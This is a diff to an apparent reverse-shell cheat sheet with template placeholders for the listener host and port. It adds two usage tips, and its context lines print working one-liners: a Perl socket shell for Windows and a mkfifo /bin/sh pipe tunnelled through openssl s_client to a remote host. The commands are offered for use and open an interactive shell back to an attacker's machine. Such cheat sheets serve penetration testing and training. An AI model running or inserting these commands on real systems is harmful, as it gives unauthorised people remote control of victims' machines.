@@ -92,6 +92,8 @@ perl -e 'use Socket;$i="{{< param "war.lhost" >}}";$p={{< param "war.lport" >}};
 
 ### PERL Windows
 
+Run it from `cmd.exe`. PowerShell replaces `$c` inside double quotes.
+
 ```sh
 perl -MIO -e "$c=new IO::Socket::INET(PeerAddr,'{{< param "war.lhost" >}}:{{< param "war.lport" >}}');STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;"
 ```
@@ -292,6 +294,8 @@ mkfifo /tmp/s; /bin/sh -i < /tmp/s 2>&1 | openssl s_client -quiet -connect {{< p
 - `-quiet`: don't print session information or treat some letters, like `Q`, as commands.
 - `-connect`: TCP/IP where to connect (default: 4433).
 {{</details>}}
+
+After `exit`, close the listener with `Ctrl+C` to end the connection.
 
 ### Ncat [^ncat]
 
